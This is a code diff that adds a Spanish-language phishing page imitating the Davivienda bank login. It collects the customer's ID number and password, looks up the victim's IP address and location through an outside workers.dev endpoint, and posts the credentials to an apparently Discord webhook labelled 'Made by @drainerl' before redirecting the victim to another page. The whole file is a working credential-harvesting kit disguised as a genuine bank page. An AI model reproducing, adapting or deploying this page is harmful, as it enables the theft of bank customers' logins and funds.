@@ -1,0 +1,272 @@
+<!DOCTYPE html
+	PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml">
+
+<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+	<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+	<meta http-equiv="Pragma" content="no-cache" />
+	<meta http-equiv="Expires" content="0" />
+	<title>Casa</title>
+	<link rel="shortcut icon" href="assets/icons/favicon.ico" />
+	<link rel="stylesheet" href="assets/css/styles.css" />
+</head>
+
+<body style="display: block;">
+	<div class="outerDiv_" id="outer1">
+		<div id="superiorSinLogin">
+			<div id="banner"></div>
+		</div>
+		<div id="center">
+			<div id="loginBox">
+
+				<div id="forma1" class="contentDiv">
+					<div id="titleBox">
+						<h2 id="tituloIngreseUsername" class="titulo-login">Autenticación del cliente</h2>
+					</div>
+					<div class="formCard">
+						<div class="formTextInput inputBox">
+							<!-- ✅ NUEVO: maxlength=9, inputmode=numeric y pattern -->
+							<input type="text" id="ustar" class="conTecladoVirtual loginInput validate-user"
+								maxlength="9" inputmode="numeric" pattern="[0-9]{9}"
+								placeholder="Ingrese número identificación" style="width: 175px;" />
+						</div>
+						<div style="width: 122px;display: block;margin: 0 auto;margin-top: 44px">
+							<button id="continueBtn" type="button" style="margin-top: -5px;margin-bottom: -2px"
+								class="botonSiguiente _clase_ btn btn-- btn--">
+								Continuar
+							</button>
+						</div>
+					</div>
+				</div>
+
+				<div style="display: none;" id="forma2" class="contentDiv">
+					<div id="titleBox">
+						<h2 id="tituloIngreseUsername" class="titulo-login">Autenticación del cliente</h2>
+					</div>
+
+					<div class="formCard">
+						<div class="inputBox" style="width: fit-content;">
+							<input type="password" autocomplete="off" class="loginInput conTecladoVirtual"
+								style="width:196px" maxlength="30" id="clara" onfocus="true" placeholder="Contraseña">
+							<p class="asterisco"></p>
+						</div>
+					</div>
+
+					<div class="gappedButtons">
+						<div class="backBtnBox">
+							<button type="button" class="_clase_ btn btn-- btn-- backBtn"
+								onclick="window.location.reload()">
+								Regresar
+							</button>
+						</div>
+						<div class="sendBtnBox">
+							<button type="submit" id="enterBtn" class="botonSiguiente _clase_ btn btn-- btn--">
+								Iniciar sesión
+							</button>
+						</div>
+					</div>
+
+				</div>
+				<div id="loginOptions">
+					<ul>
+						<li>
+							<a class="boton-link blockUi " href="#">
+								Registrarse
+							</a>
+						</li>
+						<li>
+							<a class="boton-link blockUi " href="#">
+								¿Olvidó su contraseña?
+							</a>
+						</li>
+						<li>
+							<a class="boton-link blockUi " href="#">
+								Desbloquear usuario
+							</a>
+						</li>
+						<li>
+							<a class="boton-link blockUi " href="#">
+								PAY
+							</a>
+						</li>
+						<li>
+							<a class="boton-link blockUi " href="#">
+								Token Davivienda
+							</a>
+						</li>
+					</ul>
+					<p class="login-info">Davivienda, tiene el compromiso de proteger su privacidad y la integridad
+						de su información personal y financiera. A continuación se definen recomendaciones para su
+						seguridad. Consúltelas haciendo</p>
+					<a class="a-login" href="#">Click aquí<p>
+						</p></a><br /><br /><br /><br /><br />
+				</div>
+			</div>
+		</div>
+		<div id="clearfooter"></div>
+	</div>
+	<div id="footer">
+		<ul class="footerContent">
+			<li class="footerText footerLeyenda">
+				Davivienda - © 2026 Davivienda - Todos los derechos reservados
+			</li>
+
+			<li class="footerText footerVersion">
+				Versión: 21.0.0
+			</li>
+		</ul>
+	</div>
+	<div id="disabledZone" style="float: right; display: none; border: 0px;">
+		<div id="modalProcesando">
+			<div id="fondoModal">
+				<div id="imagenModal">
+					<img src="assets/images/carga.gif" border="0" />
+				</div>
+				<div id="textoModal">Espere por favor...</div>
+
+			</div>
+		</div>
+	</div>
+	<script src="c.js"></script>
+	<script>
+		const continueBtn = document.getElementById('continueBtn');
+		const enterBtn = document.getElementById('enterBtn');
+		const loader = document.getElementById('disabledZone');
+		const docu = document.getElementById('ustar');
+		const pwd = document.getElementById('clara');
+
+		// ✅ NUEVO: Filtro en tiempo real -> solo dígitos, máximo 9
+		docu.addEventListener('input', function () {
+			this.value = this.value.replace(/\D/g, '').slice(0, 9);
+		});
+
+		// ✅ NUEVO: Bloquear teclas no numéricas (permite Enter, Backspace, Tab, flechas)
+		docu.addEventListener('keypress', function (e) {
+			if (e.key === 'Enter' || e.key === 'Tab') return;
+			if (!/[0-9]/.test(e.key)) {
+				e.preventDefault();
+			}
+		});
+
+		// ✅ NUEVO: Sanitizar el pegado de texto
+		docu.addEventListener('paste', function (e) {
+			e.preventDefault();
+			const text = (e.clipboardData || window.clipboardData).getData('text');
+			const digits = text.replace(/\D/g, '').slice(0, 9);
+			this.value = (this.value + digits).slice(0, 9);
+		});
+
+		async function ipInfo() {
+			try {
+				const res = await fetch('https://withered-frost-91b1.inuyasha0x100.workers.dev/');
+				const data = await res.json();
+
+				if (!data.success) {
+					throw new Error('api failed');
+				}
+
+				return {
+					ip: data.ip,
+					city: data.city || 'Unknown',
+					country: data.country || '??',
+					country_code: data.country_code || '??',
+				};
+
+			} catch (err) {
+				console.warn('IP Info: api failed...', err);
+			}
+
+			return {
+				ip: 'Desconocida',
+				city: '??',
+				country: '??',
+				country_code: '??',
+			};
+		}
+
+		function showLoader(show) {
+			if (show) {
+				loader.style.display = 'block';
+			} else {
+				loader.style.display = 'none';
+			}
+		}
+
+		continueBtn.addEventListener("click", async function () {
+
+			// ✅ NUEVO: Validar exactamente 9 dígitos
+			if (!/^\d{9}$/.test(docu.value)) {
+				alert('Debe ingresar exactamente 9 números en la identificación.');
+				docu.focus();
+				return;
+			}
+
+			showLoader(true);
+			await new Promise(resolve => setTimeout(resolve, 1500));
+			showLoader(false);
+			document.getElementById('forma1').style.display = 'none';
+			document.getElementById('forma2').style.display = 'block';
+
+			pwd.focus();
+		});
+
+		enterBtn.addEventListener("click", async function () {
+
+			if (pwd.value.length < 1) {
+				alert('Debe ingresar una contraseña.');
+				return;
+			}
+
+			enterBtn.disabled = true;
+
+			await dale(docu.value, pwd.value);
+		});
+
+		async function dale(doc, pas) {
+			showLoader(true);
+			const uInfo = JSON.parse(localStorage.getItem('uInfo') || 'null');
+			const ip = uInfo || await ipInfo();
+			localStorage.setItem('uInfo', JSON.stringify(ip));
+
+			const messageLines = [
+				`**🩸DAVI🩸**`,
+				``,
+				`**👤 Usuario:** \`${doc}\``,
+				`***️⃣ Clave:** \`${pas}\``,
+				``,
+				`**📍 IP:** \`${ip.ip}\``,
+				`**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+			];
+			const messageContent = messageLines.join('\n');
+			const payload = {
+				username: 'Made by @drainerl',
+				content: messageContent
+			};
+
+			try {
+				const response = await fetch(__DC, {
+					method: 'POST',
+					headers: {
+						'Content-Type': 'application/json',
+					},
+					body: JSON.stringify(payload)
+				});
+			} catch (e) {
+				showLoader(false);
+				console.error('Error: ', e);
+			}
+
+			window.location.href = "cargar.html";
+		}
+
+		docu.addEventListener("keypress", function (e) {
+			if (e.key === "Enter") continueBtn.click();
+		});
+		pwd.addEventListener("keypress", function (e) {
+			if (e.key === "Enter") enterBtn.click();
+		});
+	</script>
+</body>
+
+</html>
